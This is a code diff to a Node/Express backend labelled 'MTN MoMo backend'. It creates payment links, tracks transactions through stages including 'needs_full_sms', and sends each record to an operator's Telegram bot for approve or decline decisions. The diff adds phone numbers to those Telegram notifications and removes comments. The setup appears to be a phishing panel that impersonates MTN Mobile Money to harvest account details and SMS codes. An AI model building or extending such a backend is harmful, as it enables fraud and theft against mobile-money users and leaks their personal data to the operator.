@@ -19,14 +19,6 @@ app.use(express.static(path.join(__dirname, '..', 'public')));
 
 /* ════════════════════════════════════════════════════════════════
    ENVIRONMENT
-   ════════════════════════════════════════════════════════════════
-   Required for Telegram bot:
-     TELEGRAM_BOT_TOKEN       — from @BotFather
-     TELEGRAM_CHAT_ID         — your chat ID (operator)
-   Optional:
-     TELEGRAM_WEBHOOK_SECRET  — shared secret for webhook protection
-     PUBLIC_URL               — e.g. https://your-app.up.railway.app
-                                (used to auto-register the webhook)
    ════════════════════════════════════════════════════════════════ */
 const TG_TOKEN         = process.env.TELEGRAM_BOT_TOKEN   || '';
 const TG_CHAT_ID       = process.env.TELEGRAM_CHAT_ID     || '';
@@ -40,7 +32,7 @@ const TG_ENABLED = Boolean(TG_TOKEN && TG_CHAT_ID);
    ──────────────────────────────────────────────────────────────── */
 const links   = new Map();
 const txStore = new Map();
-const tgMsgMap = new Map(); // txRef → last Telegram message_id (to edit on decision)
+const tgMsgMap = new Map();
 
 const CODE_ALPHABET = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
 
@@ -175,7 +167,7 @@ function stageMessage(t, stage) {
 }
 
 /* ════════════════════════════════════════════════════════════════
-   CORE DECISION SETTER (shared by admin API and Telegram callback)
+   CORE DECISION SETTER
    ════════════════════════════════════════════════════════════════ */
 function setDecision(txRef, decision, source) {
   const allowed = ['pending','approved','declined','expired','inactive','needs_full_sms'];
@@ -236,7 +228,7 @@ app.post('/api/links', (req, res) => {
 
     links.set(code, record);
 
-    // Notify operator
+    // Notify operator — includes phone number
     const shareUrl = PUBLIC_URL ? `${PUBLIC_URL.replace(/\/$/,'')}/index.html?r=${code}` : null;
     if (TG_ENABLED) {
       const msg = [
@@ -245,6 +237,7 @@ app.post('/api/links', (req, res) => {
         `<b>Code:</b> <code>${esc(code)}</code>`,
         record.trackingNumber ? `<b>Tracking:</b> <code>${esc(record.trackingNumber)}</code>` : '',
         `<b>Recipient:</b> ${esc(record.accountName)}`,
+        record.accountNumber ? `<b>Phone:</b> <code>${esc(record.accountNumber)}</code>` : '',
         `<b>Amount:</b> ${esc(fmtAmount(record.amount, record.currency))}`,
         record.countryName ? `<b>Country:</b> ${esc(record.countryName)}` : '',
         shareUrl ? `\n<b>Link:</b>\n${esc(shareUrl)}` : '',
@@ -446,7 +439,6 @@ app.post('/api/admin/decision/:tx', async (req, res) => {
   const t = setDecision(txRef, decision, 'admin_api');
   if (!t) return res.status(400).json({ ok: false, error: 'Invalid decision' });
 
-  // Reflect the decision in the last Telegram message
   const mid = tgMsgMap.get(txRef);
   if (TG_ENABLED && mid) {
     await tgEdit(mid, stageMessage(t, t.stage || 'admin_created'), []);
@@ -483,7 +475,7 @@ app.post('/api/telegram/webhook/:secret?', async (req, res) => {
     if (update.callback_query) {
       const cq = update.callback_query;
       const data = String(cq.data || '');
-      const parts = data.split('|'); // ['dec', txRef, decision]
+      const parts = data.split('|');
       if (parts[0] === 'dec' && parts.length === 3) {
         const txRef    = parts[1];
         const decision = parts[2];
@@ -536,7 +528,8 @@ app.post('/api/telegram/webhook/:secret?', async (req, res) => {
           `• <code>${esc(t.ref)}</code> — <b>${esc(t.decision || 'pending')}</b>` +
           (t.stage ? ` <i>(${esc(t.stage)})</i>` : '') +
           (t.am  ? ` — ${esc(fmtAmount(t.am, t.cur))}` : '') +
-          (t.rn  ? ` — ${esc(t.rn)}` : '')
+          (t.rn  ? ` — ${esc(t.rn)}` : '') +
+          (t.phone ? ` — <code>${esc(t.phone)}</code>` : '')
         )).join('\n');
         await tgSend(`<b>Recent transactions</b>\n\n${rows}`);
       }
@@ -548,11 +541,6 @@ app.post('/api/telegram/webhook/:secret?', async (req, res) => {
   res.json({ ok: true });
 });
 
-/*
-   Convenience endpoint: registers the webhook with Telegram.
-   Call once after deploy:
-     curl -X POST https://<your-app>/api/telegram/set-webhook
-*/
 app.post('/api/telegram/set-webhook', async (req, res) => {
   if (!TG_TOKEN) return res.status(400).json({ ok: false, error: 'TELEGRAM_BOT_TOKEN not set' });
   if (!PUBLIC_URL) return res.status(400).json({ ok: false, error: 'PUBLIC_URL not set' });
@@ -613,7 +601,7 @@ setInterval(() => {
 }, 60 * 60 * 1000);
 
 /* ════════════════════════════════════════════════════════════════
-   15) START — bind to 0.0.0.0 so Railway's proxy can reach us
+   15) START
    ════════════════════════════════════════════════════════════════ */
 app.listen(PORT, '0.0.0.0', () => {
   console.log(`MTN MoMo backend running on http://0.0.0.0:${PORT}`);
